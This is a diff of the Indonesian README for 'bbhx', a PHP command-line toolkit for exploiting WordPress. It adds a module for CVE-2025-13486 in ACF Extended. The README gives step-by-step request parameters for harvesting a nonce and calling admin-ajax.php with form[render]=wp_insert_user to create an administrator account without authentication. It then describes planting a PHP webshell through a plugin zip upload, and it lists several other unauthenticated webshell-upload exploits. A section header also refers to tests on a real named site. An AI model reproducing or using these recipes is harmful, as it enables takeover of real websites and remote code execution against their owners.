@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.3.0`
+**Versi:** `2.4.0`
 **Bahasa:** PHP 8.1+ (single file, CLI)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
@@ -23,7 +23,20 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.3.0 (rilis terakhir) — modul Ninja Forms File Uploads (CVE-2026-0740)
+### v2.4.0 (rilis terakhir) — modul ACF Extended (CVE-2025-13486)
+
+- **Modul unauth baru** buat `acf-extended` 0.9.0.5 – 0.9.1.1 (butuh plugin aktif + ACF Pro, dan **halaman yang nge-render form ACF Extended**):
+  - Step 1: cari halaman yang bocorin nonce (`bbhx_page_urls()`: home, REST `pages`/`posts`, fallback link homepage + sitemap; maks 60 URL) → `GET` → ambil `nonce` + `acf_version` dari inline script `acf.data = {...}` (`"nonce":"<hex>","acf_version":"X.Y.Z"`). Nonce `acf_nonce` ini sama buat semua visitor anonim (uid 0, valid 12–24 jam), jadi gak perlu cookie/login.
+  - Step 2: `POST /wp-admin/admin-ajax.php` (hook `wp_ajax_nopriv_acfe/form/render_form_ajax`): `action=acfe/form/render_form_ajax`, `nonce`, `form[render]=wp_insert_user`, `form[user_login]`, `form[user_email]`, `form[user_pass]`, `form[role]=administrator`.
+  - Kenapa jalan: `render_form_ajax()` → `acfe_form($form)` → `prepare_form()` ngecek `is_callable($form['render'])` lalu manggil `call_user_func_array($form['render'], array($form))` → `wp_insert_user($form)` **bikin user administrator baru** tanpa login. (Response-nya HTML form `<form ... class="acfe-form">`, bukan JSON.)
+  - Step 3: verifikasi dengan login pakai akun baru (`wp_login`), lalu akun itu masuk antrian kredensial → jalur login + pasang shell yang sama (`REST media upload` → `plugin zip upload` → `theme editor` → `plugin editor`). Jadi modul ini **auth bypass → admin dulu**, shell didapat lewat plugin zip upload (`wp-content/plugins/bbhxshell/bbhxshell.php`); tipe shell di output dikasih label `[admin baru via acf-extended]`.
+  - Versi ≥ 0.9.2: langsung warning "sudah ditambal" + skip. Kalau versi gak kebaca / readme dipalsuin, request AJAX ke plugin 0.9.2 dibales HTTP 400 `0` → login gagal → modul lapor jujur akun gak dibuat.
+  - Tanpa halaman form (nonce gak ketemu): modul lapor `nonce acf_nonce gak ketemu di halaman mana pun` dan gagal, gak maksa.
+- `vuln_db()` nambah `acf-extended` max `0.9.1.1` (CVE-2025-13486, tipe `Auth Bypass -> RCE`); `probe_plugin_files()` nambah `acf-extended.php`; versi dari `Stable tag` di `readme.txt`.
+- `acquire_shell()`: setelah plugin unauth lain, sebelum tahap login — blok `acf-extended` bikin admin baru; kredensialnya digabung ke antrian login (`$combos`), lalu `shell`/`cmd` jalan kayak biasa.
+- `selftest` nambah cek: matching versi `acf-extended` (0.9.1.1 kena; 0.9.2/0.9.3 aman) dan parser `acfe_parse_nonce()` (ambil `nonce`+`acf_version` dari `acf.data`; `"nonce"` lain di halaman non-ACF di-skip; body kosong → null).
+
+### v2.3.0 — modul Ninja Forms File Uploads (CVE-2026-0740)
 
 - **Modul unauth baru** buat `ninja-forms-uploads` ≤ 3.3.26 (butuh plugin inti `ninja-forms` aktif; **gak butuh form / field upload beneran**):
   - Step 1: `POST wp-admin/admin-ajax.php` `action=nf_fu_get_new_nonce&field_id=<16 digit random 1-9>` → di ≤ 3.3.26 nonce dibikinin buat field_id sembarang (tanpa cek field/form) → `{"success":true,"data":{"nonce":"...","nonce_expiry":...}}`.
@@ -260,7 +273,8 @@ php bbhx.php selftest
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
    3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
-   4. **Login**, lalu coba berurutan:
+   3b. **ACF Extended ≤ 0.9.1.1 (CVE-2025-13486)** — cari halaman yang bocorin nonce `acf.data` → `POST admin-ajax.php` `form[render]=wp_insert_user` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya (jadi bukan shell langsung).
+   4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended), lalu coba berurutan:
       - **REST media upload** — `POST /?rest_route=/wp/v2/media` + `X-WP-Nonce` (normalnya ditolak WP karena mime `.php` gak diizinkan; tetap dicoba kalau-kalau ada filter mime).
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
       - **Theme editor** — `theme-editor.php`: inject snippet shell setelah `<?php`. **Tema non-aktif dicoba dulu** (lebih aman + gak kena loopback check WP).
@@ -272,7 +286,7 @@ php bbhx.php selftest
 
 ## Modul unauth (tanpa kredensial)
 
-Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat diverifikasi `?bbhx=echo BBHX_OK`.
+Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: `acf-extended` gak upload shell langsung — dia bikin akun administrator baru dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
 
 | Plugin | Rentan | CVE | Endpoint | Shell mendarat di |
 |---|---|---|---|---|
@@ -284,6 +298,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama kayak `pro-elements` (plugin Elementor Pro asli) | `wp-content/uploads/elementor/forms/<uniqid>.php` |
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | `wp-admin/admin-ajax.php` → `action=forminator_submit_form_custom-forms`, forged record di field Select (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) + upload payload | `wp-content/uploads/forminator/<form_id>_<wp_hash>/uploads/<random12>-<shell>.php` (URL dicari via REST media) |
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | `wp-admin/admin-ajax.php` → `action=nf_fu_get_new_nonce` (field_id random) lalu `action=nf_fu_upload` multipart file `image.jpg` + parameter `image_jpg=<nama tujuan>` | ≤ 3.3.24: `wp-content/<shell>.php` (traversal `../../../`); 3.3.25/3.3.26: `wp-content/uploads/ninja-forms/tmp/<shell>.phtml` / `.pht` |
+| `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | halaman form ACF → nonce `acf.data` → `wp-admin/admin-ajax.php` `action=acfe/form/render_form_ajax`, `form[render]=wp_insert_user` + `form[user_login/user_email/user_pass/role]` | **bukan shell:** bikin user administrator `bbhx_<hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 
 ### Catatan per modul
 
@@ -322,7 +337,15 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Eksekusi `.pht`/`.phtml`**: cuma jalan kalau web server map ekstensi itu ke PHP handler (Apache umumnya `AddType application/x-httpd-php .pht .phtml`; nginx/php-fpm biasanya cuma `.php`). Kalau file ke-upload tapi gak dieksekusi, modul lapor jelas + URL file-nya, bukan ngaku sukses.
   - **Catatan `.htaccess` tmp**: plugin nulis `wp-content/uploads/ninja-forms/tmp/.htaccess` (`ForceType application/octet-stream`, `Content-Disposition: attachment`, `FilesMatch` image). Itu **bukan** pemblokir eksekusi PHP — cuma header; `mod_php`/php-fpm tetep jalanin `.php`/`.pht` sesuai handler server. Di `php -S` `.htaccess` diabaikan.
   - **Versi**: deteksi dari `Stable tag` di `readme.txt` (3.3.37 readme nulis `Stable tag: 3.3.37`); alternatif dari blog Lexfo: `nfpluginsettings.js?ver=<versi>` yang ke-load di homepage.
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **acf-extended (CVE-2025-13486)** — modul unauth untuk Advanced Custom Fields: Extended 0.9.0.5 – 0.9.1.1 (fixed 0.9.2):
+  - **Syarat target**: plugin `acf-extended` **aktif** (memang cuma jalan kalau ACF Pro aktif — `acfe_has_acf()` ngecek `defined('ACF_PRO')`), versi ≤ 0.9.1.1, dan ada **halaman published yang nge-render form ACF Extended** (di lab: shortcode `[acfe_form name="..."]`; widget form juga sama). Halaman itu manggil `acf_enqueue_scripts()`, lalu `ACF_Assets::print_footer_scripts()` nyetak inline `acf.data = {... "nonce":"<hex>","acf_version":"..." ...}` di footer.
+  - **Nonce**: `wp_create_nonce('acf_nonce')` untuk visitor anonim (uid 0) = sama buat semua orang, berlaku 12–24 jam (2 tick), gak butuh cookie/sesi. `acfe_find_nonce()` scan URL dari `bbhx_page_urls()` (home, REST `pages` 30 + `posts` 10, fallback link homepage/sitemap; maks 60) dan cocokin pola `"nonce":"<hex>","acf_version":"..."` (nonce plugin lain di halaman non-ACF di-skip).
+  - **Request exploit**: `POST /wp-admin/admin-ajax.php` (`application/x-www-form-urlencoded`): `action=acfe/form/render_form_ajax`, `nonce`, `form[render]=wp_insert_user`, `form[user_login]=bbhx_<6hex>`, `form[user_email]=bbhx_<hex>@<host>`, `form[user_pass]=<random>`, `form[role]=administrator`. Handler nopriv-nya (`module-form-front.php`) cuma cek `acf_verify_ajax()` (nonce) lalu `acfe_form($_POST['form'])` → `render_form()` → `prepare_form()`: `is_callable($form['render'])` → `call_user_func_array('wp_insert_user', array($form))`.
+  - **Response & verifikasi**: sukses = HTML form ACF (`<form method="post" class="acfe-form" ...>`) — **bukan JSON**, dan plugin tetap lanjut render form walau user gagal dibuat (mis. login sudah ada). Karena itu tool gak ngandelin pola response: bukti sukses = `wp_login($h, <user baru>, <pass>)` berhasil. Kalau login gagal → warning `akun admin gagal dibuat/di-login`.
+  - **Versi ≥ 0.9.2**: `prepare_form()` udah gak manggil callable dari input; modul langsung warning "sudah ditambal" + skip. Kalau versi gak kebaca / readme dipalsuin, request tetap dikirim, plugin patched balas **HTTP 400 body `0`**, login gagal, modul lapor jujur.
+  - **Efek samping**: bikin akun admin baru tiap run (username random `bbhx_<6hex>`) — gak disimpan di state; hapus manual setelah selesai (`wp user delete <login>` / Users di wp-admin). Setelah login, shell didapat lewat plugin zip upload (`wp-content/plugins/bbhxshell/bbhxshell.php`, halaman Plugins → `bbhxshell` kelihatan; hapus foldernya buat bersih-bersih).
+  - **Batasan**: kalau halaman form gak ada di daftar URL yang dipindai (REST dibatasi, gak ada link/sitemap) atau form-nya cuma di halaman yang butuh login, nonce gak ketemu → modul gagal jujur. Kalau plugin aktif tapi ACF Pro gak ada, ACF Extended sendiri gak load (gak ada handler AJAX) → nonce juga gak bakal muncul.
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
 
 ### Hasil tes lab lokal
 
@@ -341,6 +364,9 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `ninja-forms-uploads` | 3.3.24 (emulasi lab dari 3.3.37) | plugin asli 3.3.37 (premium, gak ada di wp.org) + patch lab balik ke logika rentan ≤ 3.3.24 | `vuln` hit CVE-2026-0740; `shell` **tanpa `-U/-P`** → `[ninja-forms-uploads (CVE-2026-0740 temp-name traversal)]`, file mendarat di `wp-content/bbhx.php`, `cmd` → `BBHX_CMD_OK`; `cmd` jalan |
 | `ninja-forms-uploads` | 3.3.26 (emulasi lab dari 3.3.37) | plugin asli 3.3.37 + patch lab (sanitize + blacklist 40 ekstensi, tanpa whitelist) | `shell` → coba `.pht` di `tmp/bbhx.pht`; `php -S` **gak eksekusi `.pht`** → output jujur "file ke-upload (HTTP 200) tapi TIDAK dieksekusi sbg PHP", gak ngaku sukses |
 | `ninja-forms-uploads` | 3.3.37 (asli patched, aktif) | plugin asli 3.3.37 | `shell` → warning "sudah ditambal" + skip, gak ada request upload |
+| `acf-extended` | 0.9.1.1 (aktif) | zip wp.org `acf-extended.0.9.1.1` + ACF free 6.8.13.1 + mu-plugin emulasi ACF PRO (lihat catatan) | `vuln` hit CVE-2025-13486; halaman lab `?page_id=22` (`[acfe_form name="labform"]`) bocorin `nonce`+`acf_version`; `shell` **tanpa `-U/-P`** → akun admin baru `bbhx_<hex>` dibuat, login OK, `plugin zip upload` → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin baru via acf-extended]`), `cmd` → `BBHX_CMD_OK` |
+| `acf-extended` | 0.9.2 (aktif, patched) | zip wp.org `acf-extended.0.9.2` | enum baca 0.9.2 → warning "sudah ditambal" + skip, gak ada akun dibuat; readme dipalsuin jadi 0.9.1.1 (paksa coba exploit) → request dikirim, AJAX balas HTTP 400 body `0`, login gagal, output jujur `akun admin gagal dibuat/di-login`, gak ada user baru |
+| `acf-extended` | 0.9.1.1 tanpa halaman form | halaman form diganti teks biasa (`?page_id=22`) | `shell` → warning `nonce acf_nonce gak ketemu di halaman mana pun`, gagal jujur, gak ada akun dibuat |
 
 Catatan jujur soal tes:
 
@@ -349,6 +375,7 @@ Catatan jujur soal tes:
 - `pro-elements` di lab = plugin asli dari zip `proelements.org` (4.1.0 & 4.4.2), gak disuntik patch.
 - `forminator` di lab = plugin asli dari zip (1.56.1 & 1.56.2), gak disuntik patch. Form lab dibikin lewat `wp-cli eval-file` (form custom + halaman shortcode `[forminator_form id="..."]`); versi 1.56.1 zip nulis `Stable tag: 1.56.0` di readme tapi changelog teratas `= 1.56.1`, jadi enum ambil changelog. Eksekusi shell di lab jalan karena `php -S` abaikan `.htaccess` Forminator; di Apache `.htaccess` itu bakal matiin PHP di folder uploads (lihat catatan modul).
 - `ninja-forms-uploads` itu plugin premium (gak ada di downloads.wordpress.org; zip 3.3.24/3.3.26 gak tersedia gratis). Di lab dipakai **plugin asli 3.3.37** (ninja-forms inti 3.16.4) yang `get_new_nonce()`, `_validate()`, dan `_process()`-nya dipatch di lab balik ke logika rentan sesuai blog Lexfo/Ambionics: varian **3.3.24** (temp-name mentah + traversal, tanpa cek konten/ekstensi tujuan) dan varian **3.3.26** (`sanitize_file_name` + blacklist 40 ekstensi, tanpa whitelist), plus `Stable tag` readme disamain biar enum baca versi yang diemulasi. Jadi **bukan zip 3.3.24/3.3.26 asli** — yang dites adalah alur exploit terhadap logika rentan yang direkonstruksi dari blog; versi 3.3.37 asli dites terpisah dan beneran nolak (warning "sudah ditambal"). Vektor `.phtml` (3.3.25) belum dites lab terpisah, cuma ikut tabel blog. Di `php -S`, `.pht` gak dieksekusi (cuma `.php`), jadi tes 3.3.26 berhenti di "file ke-upload tapi tidak dieksekusi" — itu memang perilaku yang diharapkan dari laporan jujur tool.
+- `acf-extended` di lab = **plugin asli 0.9.1.1 & 0.9.2 dari downloads.wordpress.org** (gak dipatch). Tapi ACF Extended butuh **ACF Pro**, sedangkan yang ada di lab cuma **ACF free 6.8.13.1** (gak ada folder `pro/`). Supaya ACF Extended mau load, lab pakai mu-plugin `wp-content/mu-plugins/00-acf-pro-emu.php` yang (1) `define('ACF_PRO', true)` dan (2) daftarin 4 field type Pro yang dipanggil ACF Extended saat init (`clone`, `repeater`, `flexible_content`, `gallery`) sebagai stub minimal (`acf_field` kosong). Jadi **bukan ACF Pro asli** — yang dites adalah plugin ACF Extended asli (kode rentan `prepare_form()` + handler AJAX-nya) di atas stub Pro. Alur exploit yang dipakai (`acf_enqueue_scripts` → `acf.data.nonce` → `render_form_ajax` → `prepare_form` → `wp_insert_user`) gak nyentuh field type Pro; stub cuma biar file-file ACF Extended selesai di-include. Halaman form lab = page ID 22 dengan shortcode `[acfe_form name="labform"]` (gak perlu bikin post `acfe-form`). Tes negatif: (a) 0.9.2 asli → skip by versi; (b) 0.9.2 asli + readme dipalsuin `0.9.1.1` → request tetap dikirim, balasan HTTP 400 `0`, login gagal; (c) 0.9.1.1 tanpa halaman form → nonce gak ketemu. Belum dites: widget Gutenberg form ACF Extended, `[acf_form]` ACF core, situs dengan ACF Pro asli.
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -381,7 +408,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.3.0" },
+  "tool": { "name": "bbhx", "version": "2.4.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -462,6 +489,7 @@ rm -f /tmp/bbhx_*
   - `wp-content/uploads/elementor/forms/*.php` (hasil exploit PRO Elements / Elementor Pro; folder + `index.php`/`.htaccess`-nya biarin aja kalau formnya masih dipakai)
   - `wp-content/uploads/forminator/<form_id>_<hash>/uploads/*.php` + file dummy `*.png` (hasil exploit Forminator; di WordPress asli file ini juga muncul sebagai attachment Media, hapus lewat Media Library / `wp post delete <id> --force` biar bersih)
   - `wp-content/<shell>.php` (hasil traversal Ninja Forms File Uploads ≤ 3.3.24) atau `wp-content/uploads/ninja-forms/tmp/<shell>.pht` / `.phtml` / `.php` + folder `wp-content/uploads/ninja-forms/` (hasil NFU ≤ 3.3.26; kalau folder tmp gak dipakai form lain, hapus aja sekalian, tapi `.htaccess`-nya dibikin ulang plugin kalo upload lagi)
+- Akun admin yang dibikin modul ACF Extended (`bbhx_<6hex>`, role administrator): hapus lewat `php wp-cli.phar user delete <login>` atau wp-admin → Users (plus konten yang sempat dibuat akun itu kalau ada).
 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
@@ -481,7 +509,7 @@ DB bawaan ada di fungsi `vuln_db()` dalam `bbhx.php` — formatnya array:
 
 Entri cocok kalau versi terdeteksi `<= max` (`version_compare`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.3.0**:
+Isi bawaan **v2.4.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
@@ -494,6 +522,7 @@ Isi bawaan **v2.3.0**:
 | `elementor-pro` | ≤ 4.2.1 | CVE-2026-32475 | sama (plugin Elementor Pro asli) |
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | Forminator custom form: forged Select record → upload `.php` unauth |
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | Ninja Forms File Uploads: POST temp-name (`image_jpg`) dipakai mentah → traversal `.php` (≤ 3.3.24) / `.pht` di tmp (≤ 3.3.26) unauth |
+| `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | `form[render]` callable di `prepare_form()` → `call_user_func_array(wp_insert_user)` = bikin admin unauth (butuh halaman form ACF buat nonce) |
 
 ---
 
@@ -517,3 +546,4 @@ bbhx/
 - CVE-2026-32475 — Elementor Pro / PRO Elements ≤ 4.2.1 `modules/forms/fields/upload.php` `validation()` pakai `return` (bukan `continue`) saat field upload non-required ketemu file kosong (`UPLOAD_ERR_NO_FILE`) → file payload berikutnya lolos validasi; PoC/Nuclei: `CVE-2026-32475.yaml`, Patchstack (timing brute-force nama file), Wordfence
 - CVE-2026-15748 — Forminator ≤ 1.56.1 custom form: forged Select record (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) → unauth upload `.php` (fixed 1.56.2)
 - CVE-2026-0740 — Ninja Forms File Uploads ≤ 3.3.26: parameter POST `image_jpg` (slug nama file `image.jpg`) dipakai mentah sbg nama file tujuan `move_uploaded_file()` → traversal `.php` (≤ 3.3.24), `.phtml`/`.pht` di `uploads/ninja-forms/tmp/` (3.3.25/3.3.26); fixed 3.3.27; blog Lexfo/Ambionics `blog.lexfo.fr/ninja-forms-uploads_rce.html`, GHSA-v8wq-rjpf-669f
+- CVE-2025-13486 — ACF Extended 0.9.0.5 – 0.9.1.1: `acfe_module_form_front_render::prepare_form()` manggil `call_user_func_array($form['render'], array($form))` dari input `form[render]` di AJAX nopriv `acfe/form/render_form_ajax` → `wp_insert_user` bikin admin; fixed 0.9.2; Wordfence advisory (`wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/acf-extended/...unauthenticated-remote-code-execution-in-prepare-form`), Metasploit `wp_acf_extended_rce.rb` (CERT.PL / Marcin Dudek)
